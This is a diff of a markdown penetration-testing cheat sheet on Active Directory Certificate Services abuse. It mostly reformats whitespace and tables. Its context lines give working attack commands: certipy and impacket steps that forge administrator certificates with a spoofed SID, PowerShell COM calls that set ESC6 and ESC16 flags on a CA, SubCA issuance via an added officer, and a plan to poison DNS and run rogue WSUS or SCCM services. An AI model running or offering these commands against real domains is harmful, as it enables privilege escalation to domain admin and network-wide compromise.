@@ -115,13 +115,16 @@ authenticates as *you*, and `certipy auth` aborts with `Object SID mismatch betw
 user`. Two fixes:
 
 - **Embed the victim SID** (ESC6 lets you supply arbitrary SAN incl. the SID URL):
+
   ```bash
   certipy req ... -upn administrator@domain.local -sid S-1-5-21-<dom>-500
   ```
+
   Cert now carries UPN + Administrator's SID → passes both certipy's check and the KDC.
 - **Chain with ESC16** (below) to disable the SID extension globally, then no `-sid` needed.
 
 If `certipy auth` still refuses on SID, extract PEM and use impacket's PKINIT support:
+
 ```bash
 certipy cert -pfx administrator.pfx -nokey -out adm.crt; certipy cert -pfx administrator.pfx -nocert -out adm.key
 impacket-getTGT -cert-pem adm.crt -key-pem adm.key -dc-ip <dc> domain.local/administrator
@@ -140,15 +143,18 @@ Enabling EDITF needs writing the policy-module registry. `certutil -setreg` **re
 (fails `requires elevation`) even for a CA admin — so use the **COM API `ICertAdmin2::SetConfigEntry`**,
 which only checks ManageCA. ManageCA can also stop/start CertSvc (`sc.exe`), which `Restart-Service`
 may not. Run from any shell as the ManageCA principal (e.g. WinRM as the gMSA):
+
 ```powershell
 $CA=New-Object -ComObject CertificateAuthority.Admin; $C="DC01.domain.local\<CA>"
 $CA.SetConfigEntry($C,"PolicyModules\CertificateAuthority_MicrosoftDefault.Policy","EditFlags",(<cur> -bor 0x40000)) # ESC6
 sc.exe stop certsvc; sc.exe start certsvc
 ```
+
 Then enroll as a *Domain User* account (the gMSA is usually in Domain Computers, not Users → can't
 enroll `User`) with `-upn administrator -sid <admin-sid>` (see ESC6).
 
 **Route B — ManageCA → add Officer → approve SubCA request.**
+
 ```bash
 certipy ca -ca '<CA>' -u mgr@dom -hashes :<h> -add-officer <you>        # grant ManageCertificates
 certipy ca -ca '<CA>' -u mgr@dom -hashes :<h> -enable-template SubCA
@@ -156,7 +162,9 @@ echo y | certipy req -u <you>@dom -p pass -ca '<CA>' -template SubCA -upn admini
 certipy ca -ca '<CA>' -u <officer>@dom -p pass -issue-request <id>       # approve as officer
 echo y | certipy req -u <you>@dom -p pass -ca '<CA>' -retrieve <id>
 ```
+
 Gotchas that cause `Insufficient permissions to issue certificate`:
+
 - **Officer rights need a CertSvc restart** to load — after `-add-officer`, restart the CA.
 - The issuing principal needs **both** ManageCertificates (officer) **and** `Certificate Service DCOM
   Access` (contains Authenticated Users by default). An explicit `Deny Certificate Manager` ACE on the
@@ -362,6 +370,7 @@ $CA=New-Object -ComObject CertificateAuthority.Admin
 $CA.SetConfigEntry("DC01.domain.local\<CA>","PolicyModules\CertificateAuthority_MicrosoftDefault.Policy","DisableExtensionList","1.3.6.1.4.1.311.25.2")
 sc.exe stop certsvc; sc.exe start certsvc
 ```
+
 ```bash
 # Detect: certipy flags ESC16, or read the reg value
 certutil -config "DC01\<CA>" -getreg policy\DisableExtensionList
@@ -398,7 +407,7 @@ When a template has **EnrolleeSuppliesSubject + Server Authentication EKU** but 
 ### Target services
 
 | Service | Typical hostname | Impact of impersonation |
-|---------|-----------------|------------------------|
+| --------- | ----------------- | ------------------------ |
 | WSUS | wsus.domain.local | Push arbitrary executables as SYSTEM updates |
 | SCCM/MECM | sccm.domain.local | Deploy packages, run scripts as SYSTEM |
 | ADFS | adfs.domain.local | Intercept SAML tokens, credential harvest |
@@ -413,6 +422,7 @@ certipy find -u user@domain.local -p pass -dc-ip <dc_ip> -stdout -enabled | \
 ```
 
 Key indicators:
+
 - `Enrollee Supplies Subject: True`
 - `Extended Key Usage: Server Authentication` (OID 1.3.6.1.5.5.7.3.1)
 - **No** `Client Authentication` (OID 1.3.6.1.5.5.7.3.2)
@@ -457,6 +467,7 @@ REM < NUL: prevent interactive prompts from blocking in automated contexts
 ### Alternative: DLL/script execution as enrolled user
 
 When the enrolled user is accessed indirectly (e.g., via scheduled task DLL hijack), embed the certreq call in the payload. Critical flags:
+
 - **`-f`**: prevents overwrite confirmation prompt
 - **`< NUL`**: prevents stdin blocking in non-interactive contexts
 - Both are mandatory when running inside a task/service that loops
@@ -481,6 +492,7 @@ openssl x509 -in svc_cert.pem -noout -ext subjectAltName
 ### Next steps after cert acquisition
 
 With a valid TLS cert for a service hostname:
+
 1. Poison DNS (ADIDNS injection) → hostname resolves to attacker
 2. Stand up rogue service with the cert (HTTPS on expected port)
 3. Trigger client connection (WSUS scan, SCCM policy refresh, etc.)
@@ -490,7 +502,7 @@ With a valid TLS cert for a service hostname:
 ### Key distinction from ESC1
 
 | | ESC1 (identity theft) | TLS impersonation |
-|---|---|---|
+| --- | --- | --- |
 | EKU needed | Client Authentication | Server Authentication |
 | SAN content | UPN of target user | DNS name of target service |
 | Result | Authenticate AS the target | Impersonate a service TO clients |
